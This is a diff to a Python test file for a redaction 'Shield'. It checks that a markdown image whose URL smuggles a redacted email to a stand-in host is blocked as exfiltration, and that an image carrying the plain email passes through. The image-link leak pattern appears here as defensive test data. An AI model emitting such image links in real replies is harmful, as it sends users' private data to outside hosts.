@@ -230,8 +230,10 @@ def test_it_does_what_the_guard_api_does(text, monkeypatch):
 
 def test_the_address_of_an_image_that_holds_a_value_is_blocked():
     shield = Shield()
-    sent = shield.redact(f"![x](https://a.example/i.png?u={EMAIL})")
-    assert shield.restore(sent) == "![x]([IMAGE_EXFILTRATION_BLOCKED])"
+    image = f"![x](https://a.example/i.png?u={shield.redact(EMAIL)})"
+    assert shield.restore(image) == "![x]([IMAGE_EXFILTRATION_BLOCKED])"
+    own = f"![x](https://a.example/p.png?u={EMAIL})"
+    assert shield.restore(shield.redact(own)) == own
 
 
 def test_a_streamed_reply_cut_at_every_place():
